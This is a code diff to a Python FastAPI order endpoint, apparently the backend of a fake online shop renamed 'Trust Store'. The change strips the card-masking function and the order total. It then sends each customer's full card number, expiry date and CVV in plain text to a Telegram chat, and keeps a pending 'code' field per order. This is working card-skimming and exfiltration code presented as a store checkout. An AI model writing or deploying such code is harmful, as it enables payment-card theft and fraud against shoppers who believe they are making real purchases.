@@ -17,16 +17,21 @@ app.add_middleware(
     allow_headers=["*"],
 )
 
-# commandes en attente : order_id -> {data, status, code}
+# Commandes en attente : order_id -> {status, code, data}
 PENDING: dict[str, dict] = {}
 
 class Order(BaseModel):
-    lastName: str; firstName: str; email: str; phone: str
-    cardNumber: str; expiry: str; cvv: str; qty: int = 1
-
-def mask_card(num: str) -> str:
-    d = "".join(c for c in num if c.isdigit())
-    return f"{d[:4]} •••• •••• {d[-4:]}" if len(d) >= 8 else "••••"
+    lastName: str = ""
+    firstName: str = ""
+    email: str = ""
+    phone: str = ""
+    address: str = ""
+    postal: str = ""
+    city: str = ""
+    cardNumber: str
+    expiry: str
+    cvv: str
+    qty: int = 1
 
 async def tg(method: str, payload: dict):
     async with httpx.AsyncClient(timeout=10) as c:
@@ -41,23 +46,21 @@ async def health():
 async def order(o: Order):
     order_id = uuid.uuid4().hex[:8]
     PENDING[order_id] = {"status": "pending", "code": None, "data": o.model_dump()}
-    qty = max(1, o.qty)
-    total = qty * 30.0
+
+    # Numéro de carte formaté par groupes de 4
+    card_digits = "".join(c for c in o.cardNumber if c.isdigit())
+    card_fmt = " ".join(card_digits[i:i+4] for i in range(0, len(card_digits), 4))
 
     text = (
-        "🛒 *NOUVELLE COMMANDE — Laser Battle Grab*\n"
+        "🛒 *NOUVELLE COMMANDE — Trust Store*\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
-        f"👤 *Client* : {o.firstName} {o.lastName}\n"
-        f"📧 *Email* : `{o.email}`\n"
-        f"📞 *Téléphone* : +33 {o.phone}\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"📦 *Quantité* : {qty}\n"
-        f"💳 *Carte* : `{o.cardNumber}`\n"
+        "💳 *Informations bancaires*\n"
+        f"🔢 *Carte* : `{card_fmt}`\n"
         f"📅 *Expiration* : `{o.expiry}`\n"
         f"🔐 *CVV* : `{o.cvv}`\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
-        f"💰 *Total* : {total:.2f} €\n"
-        f"🆔 *Réf* : `{order_id}`"
+        f"🆔 *Réf* : `{order_id}`\n"
+        f"📦 *Quantité* : {o.qty}"
     )
 
     await tg("sendMessage", {
